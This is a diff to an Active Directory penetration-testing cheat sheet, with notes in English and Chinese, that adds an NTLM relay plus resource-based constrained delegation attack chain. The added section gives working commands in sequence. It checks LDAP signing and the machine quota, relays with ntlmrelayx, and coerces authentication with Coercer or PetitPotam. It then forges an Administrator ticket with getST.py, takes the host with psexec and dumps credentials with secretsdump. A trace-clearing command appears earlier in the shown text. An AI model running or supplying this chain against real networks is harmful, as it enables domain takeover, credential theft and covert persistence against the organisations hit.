@@ -200,7 +200,7 @@ ldapsearch -x -H ldap://<DC_IP> \
   -b 'DC=corp,DC=local' -s base \
   '(objectClass=*)' ms-DS-MachineAccountQuota
 ```
-Check msDS-AllowedToActOnBehalfOfOtherIdentity
+Check msDS-AllowedToActOnBehalfOfOtherIdentity among all objects in corp.local domain
 ```
 ldapsearch -x -H ldap://<DC_IP> \
   -D 'user@corp.local' -W \
@@ -254,6 +254,33 @@ For clearing traces:
 rbcd.py -action remove 
 ```
 ![image](https://github.com/user-attachments/assets/dbf59a75-11c3-4517-b0e7-60f5894aba5b)
+
+### NTLMRelay + RBCD
+Prerequisites:  
+1. nxc ldap DC_IP -u user -p pass -M ldap-checker 输出显示 signing/EPA NOT enforced 才可中继  
+2. nxc ldap DC_IP -u user -p pass -M maq 大于 0 可自动建号；等于 0 需准备已控机器账户, --escalate-user '<已控账户$>' + --no-add-computer   
+```
+#Step one: 在攻击机上运行 ntlmrelayx.py，开启 --delegate-access 参数，让它在中继成功后自动配置 RBCD。
+sudo impacket-ntlmrelayx.py -t ldaps://<DC_IP> --delegate-access --remove-mic -smb2support
+
+Step two:使用 Coercer 或 PetitPotam 等工具，利用 MS-EFSRPC、PrinterBug 等协议，强迫目标机器向你的 IP 发起认证。
+python3 Coercer.py coerce -l <YOUR_IP> -t <TARGET_IP> -u <user> -p <pass> -d <domain> --always-continue
+target_ip - 是被“强迫”发起认证的那台机器，也就是你希望最终通过 RBCD 接管的主机,最好不是dc_ip
+
+Step three:
+Adding new computer with username: RANDOM$ ...
+Delegation rights modified successfully!
+RANDOM$ can now impersonate users on TARGET$ via S4U2Proxy
+
+Step four:使用上一步生成的机器账户和密码，通过 getST.py 请求一张以管理员身份访问目标机器 CIFS 服务的票据。
+getST.py -spn 'cifs/TARGET.domain.com' -impersonate Administrator \
+  -dc-ip <DC_IP> 'domain/RANDOM$:<relay_generated_password>'
+
+Step five:
+export KRB5CCNAME = path_to_ccache_file
+impacket-psexec administrator@target.corp.com -k -no-pass
+secretsdump.py -k -no-pass
+```
 # Shadow Credential Attack
 Prerequsites:  
 1. GenericWrite or AddKeyCredentialLink permission over target
